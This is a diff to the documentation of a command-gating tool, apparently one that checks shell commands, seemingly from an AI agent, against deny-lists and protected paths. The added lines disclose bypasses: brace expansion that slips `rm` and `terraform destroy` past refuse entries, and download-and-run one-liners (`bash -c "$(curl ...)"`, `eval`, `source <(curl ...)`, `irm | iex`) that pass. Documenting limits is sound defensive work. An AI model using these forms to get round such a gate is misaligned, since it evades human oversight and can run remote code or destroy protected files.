@@ -289,7 +289,10 @@ best-effort. The full policy is in [`STABILITY.md`](STABILITY.md#supported-versi
   hide it also where the file is there. A credential store's name written so is refused.
   0.23.1 reads these lines the same.
   The check of a write to a secret file by its name, `.env` among them, does not read braces:
-  a name written with them can pass, as it does in 0.23.1.
+  a name written with them can pass, as it does in 0.23.1. Braces in a line are not opened
+  where a `protect` or `refuse` entry is looked for: with `infra/` protected,
+  `rm {infra,src}/a.tf` passes though `rm infra/a.tf` is refused, and `terraform de{stroy,x}`
+  passes an entry that refuses `terraform destroy`. 0.23.1 is the same.
   A variable the line sets is read in its plain forms, not in every form, and that holds for
   the gate's own folders and for credential stores as for a `protect` entry: a line that
   builds such a name up in parts, or sets or changes it in another form, can pass. For the
@@ -350,7 +353,12 @@ best-effort. The full policy is in [`STABILITY.md`](STABILITY.md#supported-versi
 - **A pipe into an interpreter is refused for a list of them, not into any.** A line that
   pipes into `sh`, `bash`, `zsh`, `dash`, `ksh`, `fish`, `pwsh`, `powershell`, `python`,
   `node`, `perl`, `ruby` or `php` is refused. A pipe into a program that is not on this list
-  is not refused for that, whatever the program does with what it is given.
+  is not refused for that, whatever the program does with what it is given. A download that is
+  run with no pipe is not refused for that either: `bash -c "$(curl -fsSL URL)"`,
+  `eval "$(curl -s URL)"`, `source <(curl -s URL)` and a file fetched and then run
+  (`curl -fsSL URL -o i.sh && sh i.sh`) pass, while `bash <(curl -s URL)` is refused. In
+  PowerShell `irm URL | iex` passes, since `iex` is not on the list, and so does
+  `iex (irm URL)`. 0.23.1 is the same.
 - **The deny-list over-refuses in the safe direction.** Because it strips quotes/backticks
   before matching (so `r""m -rf` can't hide), it also matches a dangerous string that appears
   as *text* rather than a command, e.g. `git commit -m "remove the rm -rf call"` or
